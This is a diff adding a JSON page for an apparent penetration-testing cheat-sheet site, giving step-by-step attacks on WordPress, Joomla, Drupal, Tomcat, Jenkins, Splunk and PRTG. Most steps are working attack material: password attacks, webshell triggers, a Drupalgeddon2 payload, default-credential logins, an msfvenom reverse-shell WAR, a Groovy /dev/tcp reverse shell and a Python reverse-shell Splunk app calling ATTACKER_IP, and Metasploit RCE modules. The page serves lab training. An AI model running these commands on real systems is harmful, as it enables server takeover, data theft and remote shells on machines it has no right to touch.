@@ -1,0 +1,697 @@
+{
+ "slug": "common-apps",
+ "title": "Common Web Applications — WordPress, Tomcat, Jenkins & More",
+ "navTitle": "",
+ "icon": "🧰",
+ "sector": "web",
+ "group": "web",
+ "groupLabel": "Web Attacks",
+ "kind": "web",
+ "order": 90,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "apps"
+ ],
+ "description": "common applications are the shortcuts in a web-heavy lab. WordPress, Joomla and Drupal leak their version and plugins; Tomcat and Jenkins expose management interfaces that deploy code; Splunk and PRTG run with high privileges and ship with default credentials. Each app has a short path from fingerprint to authenticated RCE, so learn the fingerprint, the management endpoint, and the one exploit that follows.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "common-apps-detect-the-application",
+   "title": "Detect the application",
+   "rawTitle": "Detect the application",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "common-apps-01",
+     "n": "01",
+     "title": "Fingerprint before you attack",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "whatweb -a 3 \"http://<TARGET_IP>/\"\ncurl -sS -I \"http://<TARGET_IP>/\" | grep -Ei \"server|x-powered-by|set-cookie\"\ncurl -sS \"http://<TARGET_IP>/does-not-exist-1337\" | grep -Ei \"tomcat|jenkins|wordpress|joomla|drupal|splunk|prtg\"\ncurl -sS \"http://<TARGET_IP>/robots.txt\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "generator meta tags, `wp-content`, `/administrator/`, `CHANGELOG.txt`, `X-Jenkins`, `Server: Apache Tomcat`, or a PRTG/Splunk login page.",
+      "decision": "the app is identified → jump to its section. Only a generic page → enumerate directories and vhosts first (Directory & Virtual Host page).",
+      "next": "the app-specific step.",
+      "mistake": "attacking the wrong product. A WordPress-looking login can be a custom app; confirm with at least two independent signals.",
+      "evidence": "the headers, the generator string, and the exact version."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "common-apps-wordpress",
+   "title": "WordPress",
+   "rawTitle": "WordPress",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "common-apps-02",
+     "n": "02",
+     "title": "Enumerate users and plugins",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/wp-json/wp/v2/users\" | jq '.[].slug'\ncurl -sS \"http://<TARGET_IP>/feed\" | grep -i \"<generator>\"\ncurl -sS \"http://<TARGET_IP>/\" | grep -oE \"wp-content/(plugins|themes)/[^/\\\"']+\" | sort -u\nwpscan --url \"http://<TARGET_IP>/\" --enumerate u,ap,at --plugins-detection mixed\nwpscan --url \"http://<TARGET_IP>/\" --enumerate vp --api-token <TOKEN>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "usernames, the core version, vulnerable plugins, and exposed `readme.txt` files.",
+      "decision": "a vulnerable plugin or a valid username → Step 03. Nothing obvious → try author enumeration (`/?author=1`) and directory indexing under `/wp-content/uploads/`.",
+      "next": "Step 03.",
+      "mistake": "running `wpscan --enumerate vp` without an API token. Vulnerability data needs the token; the free scan only lists what is installed.",
+      "evidence": "the user list, the plugin/theme versions, and the CVE for anything flagged."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "common-apps-03",
+     "n": "03",
+     "title": "Turn WordPress access into code execution",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "wpscan --url \"http://<TARGET_IP>/\" --password-attack xmlrpc -U <USERNAME> -P <WORDLIST>\ncurl -sS -c cookies.txt -d \"log=<USERNAME>&pwd=<PASSWORD>&wp-submit=Log+In\" \"http://<TARGET_IP>/wp-login.php\"\ncurl -sS \"http://<TARGET_IP>/wp-content/themes/twentynineteen/404.php?cmd=id\"\ncurl -sS \"http://<TARGET_IP>/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=/etc/passwd\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "valid credentials or a vulnerable plugin. Editing a theme changes the site; use an inactive theme and restore it afterwards.",
+      "lookFor": "a valid session in `cookies.txt`, `uid=` from the theme file, or file contents from a plugin LFI.",
+      "decision": "admin access → edit an inactive theme's 404 template with a webshell, then trigger it. Only a plugin LFI → read config and keys. Neither → go back to enumeration.",
+      "next": "local enumeration, or the File Inclusion page.",
+      "mistake": "editing the active theme and breaking the site. Use an inactive theme and keep a copy of the original file.",
+      "evidence": "the credential source, the modified file, the trigger URL, and the command output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "common-apps-joomla",
+   "title": "Joomla",
+   "rawTitle": "Joomla",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "common-apps-04",
+     "n": "04",
+     "title": "Enumerate Joomla",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/administrator/manifests/files/joomla.xml\" | grep -i \"<version>\"\ncurl -sS \"http://<TARGET_IP>/README.txt\" | head\ncurl -sS \"http://<TARGET_IP>/configuration.php~\" -o /dev/null -w \"%{http_code}\\n\"\njoomscan -u \"http://<TARGET_IP>/\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the exact Joomla version, backup files such as `configuration.php~` or `configuration.php.bak`, and the administrator login.",
+      "decision": "a readable backup exposes the database password → reuse it. A version with a known CVE → `searchsploit joomla <VERSION>`.",
+      "next": "Step 05.",
+      "mistake": "trusting the version in the footer. Templates and extensions can lie; confirm it from the manifest.",
+      "evidence": "the version, exposed files, and the admin URL."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "common-apps-05",
+     "n": "05",
+     "title": "Joomla admin to RCE",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "searchsploit joomla <VERSION>\ncurl -sS -c cookies.txt -d \"username=<USERNAME>&passwd=<PASSWORD>&option=com_login&task=login\" \"http://<TARGET_IP>/administrator/index.php\"\ncurl -sS -b cookies.txt \"http://<TARGET_IP>/administrator/index.php?option=com_templates&view=template&id=503&file=aGVsbG8ucGhw\"\ncurl -sS \"http://<TARGET_IP>/templates/protostar/hello.php?cmd=id\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "administrator credentials. Template editing changes the live site; use a copy and restore it.",
+      "lookFor": "a session cookie, and `uid=` from a PHP file written through the template editor.",
+      "decision": "template write works → webshell. The editor is disabled → use a vulnerable extension or the database password from Step 04.",
+      "next": "local enumeration.",
+      "mistake": "guessing the template ID. Read it from the template manager page; it differs per install.",
+      "evidence": "the login, the edited file, the trigger URL, and the output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "common-apps-drupal",
+   "title": "Drupal",
+   "rawTitle": "Drupal",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "common-apps-06",
+     "n": "06",
+     "title": "Enumerate Drupal",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/CHANGELOG.txt\" | head -20\ncurl -sS \"http://<TARGET_IP>/core/CHANGELOG.txt\" | head -20\ncurl -sS \"http://<TARGET_IP>/user/login\"\ndroopescan scan drupal -u \"http://<TARGET_IP>/\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the Drupal core version from the changelog, the login path, and the installed modules.",
+      "decision": "Drupal 7 before 7.58 or 8 before 8.5.1 → Drupalgeddon2 in Step 07. A current version → enumerate modules and users.",
+      "next": "Step 07 or module enumeration.",
+      "mistake": "assuming `/CHANGELOG.txt` is always readable. Drupal 8+ moved it to `/core/CHANGELOG.txt`; try both.",
+      "evidence": "the version, the changelog line, and the login page."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "common-apps-07",
+     "n": "07",
+     "title": "Drupalgeddon2",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "searchsploit drupalgeddon2\nmsfconsole -q -x \"use exploit/unix/webapp/drupal_drupalgeddon2; set RHOSTS <TARGET_IP>; set TARGETURI /; run; exit\"\ncurl -sS -X POST \"http://<TARGET_IP>/user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax\" --data \"form_id=user_register_form&_drupal_ajax=1&mail[#post_render][]=exec&mail[#type]=markup&mail[#markup]=id\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "Drupal 7 < 7.58 or 8 < 8.5.1, and `searchsploit` or Metasploit available. This runs code on the target; lab use only.",
+      "lookFor": "a Metasploit session or `uid=` in the response.",
+      "decision": "code execution → capture the user context and enumerate. Patched → keep the version as a finding and look for a vulnerable module.",
+      "next": "local enumeration.",
+      "mistake": "firing the exploit at a patched target and concluding the version was wrong. Confirm the version first.",
+      "evidence": "the version, the exploit, and the `id` output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "common-apps-tomcat",
+   "title": "Tomcat",
+   "rawTitle": "Tomcat",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "common-apps-08",
+     "n": "08",
+     "title": "Enumerate Tomcat",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -sV -p8080,8180,8009 <TARGET_IP>\ncurl -sS -I \"http://<TARGET_IP>:8080/manager/html\" | grep -Ei \"HTTP/|WWW-Authenticate\"\ncurl -sS \"http://<TARGET_IP>:8080/docs/\" | grep -i \"<title>\"\ncurl -sS -u \"tomcat:tomcat\" \"http://<TARGET_IP>:8080/manager/text/list\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the Tomcat version, `/manager/html` asking for Basic auth, and a successful `manager/text/list`.",
+      "decision": "default credentials work → Step 09. Manager returns `403` → the role is missing; try `/host-manager/` and the AJP port 8009.",
+      "next": "Step 09.",
+      "mistake": "stopping when `/manager/html` returns `401`. That is the login prompt, not a dead end; try the default credential list.",
+      "evidence": "the version, the manager status, and the credential that worked."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "common-apps-09",
+     "n": "09",
+     "title": "Deploy a WAR through the manager",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f war -o backup.war\ncurl -sS -u \"tomcat:tomcat\" -T backup.war \"http://<TARGET_IP>:8080/manager/text/deploy?path=/backup&update=true\"\nnc -lvnp <LOCAL_PORT>\ncurl -sS \"http://<TARGET_IP>:8080/backup/\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "a `manager-script` or `manager-gui` account. Deploying a WAR changes the target; remove it afterwards.",
+      "lookFor": "`OK - Deployed application at context path [/backup]` and a reverse connection.",
+      "decision": "deployment works → shell. Deployment denied → the account lacks `manager-script`; try `/manager/html` upload or Ghostcat on 8009.",
+      "next": "local enumeration.",
+      "mistake": "deploying to a path that already exists without `update=true`. The manager rejects it.",
+      "evidence": "the WAR, the deploy response, the shell, and the undeploy command."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "common-apps-jenkins",
+   "title": "Jenkins",
+   "rawTitle": "Jenkins",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "common-apps-10",
+     "n": "10",
+     "title": "Enumerate Jenkins",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -I \"http://<TARGET_IP>:8080/login\" | grep -Ei \"x-jenkins|server\"\ncurl -sS \"http://<TARGET_IP>:8080/api/json?pretty=true\" | head -30\ncurl -sS \"http://<TARGET_IP>:8080/login\" | grep -i \"Jenkins ver\"\ncurl -sS -I \"http://<TARGET_IP>:8080/script\" | grep -Ei \"HTTP/|Location\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the `X-Jenkins` version, anonymous read access on `/api/json`, and `/script` returning `200`.",
+      "decision": "`/script` is reachable → Step 11. It redirects to login → try default `admin:admin`, then look for anonymous build permissions.",
+      "next": "Step 11.",
+      "mistake": "assuming `/script` needs auth because the UI does. The script console is sometimes left open on internal instances.",
+      "evidence": "the version, the API response, and the `/script` status."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "common-apps-11",
+     "n": "11",
+     "title": "Execute Groovy in the script console",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "def cmd = 'id'.execute(); println cmd.text\ndef cmd = 'cat /var/lib/jenkins/flag.txt'.execute(); println cmd.text"
+      },
+      {
+       "lang": "text",
+       "code": "r = Runtime.getRuntime(); p = r.exec([\"/bin/bash\",\"-c\",\"exec 5<>/dev/tcp/<ATTACKER_IP>/<LOCAL_PORT>;cat <&5 | while read line; do $line 2>&5 >&5; done\"] as String[]); p.waitFor()"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "access to `/script` as an administrator, or a Jenkins account with `Overall/Administer`. This is code execution on the controller.",
+      "lookFor": "command output in the console, or a connection on your listener.",
+      "decision": "`id` returns → capture it and move to a shell if needed. The console rejects the script → the account is not an admin; look for build jobs you can configure.",
+      "next": "local enumeration.",
+      "mistake": "using a multi-line script with shell quoting errors. Test `id` on one line first.",
+      "evidence": "the script, the console output, and the shell."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "common-apps-splunk",
+   "title": "Splunk",
+   "rawTitle": "Splunk",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "common-apps-12",
+     "n": "12",
+     "title": "Enumerate Splunk",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -sV -p8000,8088,8089,9997 <TARGET_IP>\ncurl -sS -k \"https://<TARGET_IP>:8089/services/server/info\" | grep -Ei \"<version>|<os_name>\"\ncurl -sS -k -u \"admin:changeme\" \"https://<TARGET_IP>:8089/services/authentication/users\" | head -20\ncurl -sS -k -c cookies.txt -d \"username=admin&password=changeme\" \"http://<TARGET_IP>:8000/en-US/account/login\" -L | grep -i launcher"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the Splunk version, the OS, and a successful REST or web login with `admin:changeme`.",
+      "decision": "default credentials work → Step 13. No auth on the API → query it directly; the install may be Splunk Free.",
+      "next": "Step 13.",
+      "mistake": "scanning only 8000. The management API on 8089 often exposes version and user data, and the HEC on 8088 accepts tokens.",
+      "evidence": "the version, the OS, and the authenticated endpoint."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "common-apps-13",
+     "n": "13",
+     "title": "Deploy a Splunk app for execution",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "mkdir -p splunk_shell/bin splunk_shell/default\nprintf 'import socket,os,pty\\ns=socket.socket();s.connect((\"<ATTACKER_IP>\",<LOCAL_PORT>))\\n[os.dup2(s.fileno(),fd) for fd in (0,1,2)]\\npty.spawn(\"/bin/bash\")\\n' > splunk_shell/bin/rev.py\nprintf '[script://./bin/rev.py]\\ndisabled = 0\\ninterval = 10\\nsourcetype = shell\\n' > splunk_shell/default/inputs.conf\ntar -cvzf updater.tar.gz splunk_shell/\nnc -lvnp <LOCAL_PORT>\ncurl -sS -k -u \"admin:changeme\" -F \"appfile=@updater.tar.gz\" \"https://<TARGET_IP>:8089/services/apps/local\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "an admin login on Splunk Web or the REST API. Installing an app changes the target; remove it afterwards.",
+      "lookFor": "an app-install response and a reverse connection within one interval.",
+      "decision": "the app installs and runs → shell as the Splunk service account. Upload rejected → use the web UI's app manager with the same archive.",
+      "next": "local enumeration.",
+      "mistake": "setting the interval too high. The script only fires on the next scheduled run; use 10 seconds.",
+      "evidence": "the app archive, the install response, and the shell."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "common-apps-prtg",
+   "title": "PRTG",
+   "rawTitle": "PRTG",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "common-apps-14",
+     "n": "14",
+     "title": "PRTG authenticated RCE",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -I \"http://<TARGET_IP>:8080/index.htm\" | grep -Ei \"server|set-cookie\"\ncurl -sS -c cookies.txt -d \"loginurl=%2Fhomepage.htm&username=prtgadmin&password=Password123\" \"http://<TARGET_IP>:8080/public/checklogin.htm\" -L | grep -i welcome\nmsfconsole -q -x \"use exploit/windows/http/prtg_authenticated_rce; set RHOSTS <TARGET_IP>; set RPORT 8080; set USERNAME prtgadmin; set PASSWORD Password123; set LHOST <ATTACKER_IP>; run; exit\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "PRTG admin credentials and a version affected by CVE-2018-9276. Adding a notification changes the target.",
+      "lookFor": "a PRTG version in the page, a successful login, and a Metasploit session as `NT AUTHORITY\\SYSTEM`.",
+      "decision": "the module returns a session → local enumeration on Windows. No session → the version is patched; use the credentials for the web console and look for stored secrets.",
+      "next": "Windows privilege escalation or lateral movement.",
+      "mistake": "running the exploit without the notification feature enabled. The module needs an admin who can create notifications.",
+      "evidence": "the version, the login, the session, and the account context."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "apps",
+     "tags": [
+      "apps"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "common-apps-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "WordPress detected",
+       "`wpscan` users and plugins (Step 02)",
+       "Brute-force before enumerating"
+      ],
+      [
+       "WordPress admin",
+       "Inactive theme edit (Step 03)",
+       "Break the active theme"
+      ],
+      [
+       "Joomla backup readable",
+       "Reuse the DB password (Step 04)",
+       "Ignore it"
+      ],
+      [
+       "Drupal 7.x old",
+       "Drupalgeddon2 (Step 07)",
+       "Run it on a patched version"
+      ],
+      [
+       "Tomcat manager open",
+       "Deploy a WAR (Step 09)",
+       "Upload to an existing path"
+      ],
+      [
+       "Jenkins `/script` open",
+       "Groovy `id` (Step 11)",
+       "Assume the UI login blocks it"
+      ],
+      [
+       "Splunk defaults work",
+       "Install an app (Step 13)",
+       "Leave the app installed"
+      ],
+      [
+       "PRTG admin",
+       "Notification RCE (Step 14)",
+       "Run it without a version check"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "common-apps-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`wpscan` finds nothing",
+       "WAF or XML-RPC blocked",
+       "Try `--random-user-agent`, `--stealthy`"
+      ],
+      [
+       "Tomcat manager `401`",
+       "No credentials yet",
+       "Try default lists, then brute-force"
+      ],
+      [
+       "WAR deploy `403`",
+       "Role is `manager-gui` only",
+       "Use the HTML upload form"
+      ],
+      [
+       "Jenkins `/script` redirects",
+       "Anonymous lacks admin",
+       "Try default creds or a build job"
+      ],
+      [
+       "Splunk app upload fails",
+       "Not an admin or wrong endpoint",
+       "Use the web UI app manager"
+      ],
+      [
+       "PRTG module fails",
+       "Patched version",
+       "Check the version, try web-only access"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "common-apps-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The product and exact version, with the fingerprint that proved it.",
+      "The management endpoint and the credentials that reached it.",
+      "The vulnerable plugin, module, or CVE.",
+      "The command output or session proving execution.",
+      "Cleanup: removed WAR, app, theme edit, or notification."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "common-apps-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`wpscan --help`, `searchsploit -h`.",
+      "WPScan:",
+      "Tomcat manager:",
+      "Jenkins script console:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "common-apps-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `whatweb`, `wpscan`, `searchsploit` and `msfconsole`. `joomscan` and `droopescan` are not installed here; their steps name the package and fall back to manual checks. No target was contacted, so every step is **Documented**. Versions, default credentials and exploitability are environment dependent; Steps 03, 05, 07, 09, 11, 13 and 14 are **Advanced** and change the target."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 14,
+ "commandCount": 15
+}
